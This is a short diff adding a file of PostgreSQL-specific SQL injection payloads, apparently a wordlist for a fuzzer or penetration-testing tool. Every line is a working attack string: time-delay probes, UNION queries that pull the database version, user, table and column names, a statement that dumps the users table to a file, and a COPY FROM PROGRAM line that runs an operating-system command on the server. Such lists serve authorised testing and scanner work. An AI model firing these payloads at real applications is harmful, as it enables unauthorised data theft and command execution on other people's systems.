@@ -1,0 +1,11 @@
+# SQL Injection - PostgreSQL specific
+'; SELECT PG_SLEEP(3)--
+' UNION SELECT version(),NULL--
+' UNION SELECT current_database(),NULL--
+' UNION SELECT current_user,NULL--
+' AND 1=CAST((SELECT version()) AS INT)--
+' UNION SELECT table_name,NULL FROM information_schema.tables--
+' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--
+'; COPY (SELECT * FROM users) TO '/tmp/users.txt'--
+'; CREATE TABLE cmd_exec(cmd_output text)--
+'; COPY cmd_exec FROM PROGRAM 'whoami'--
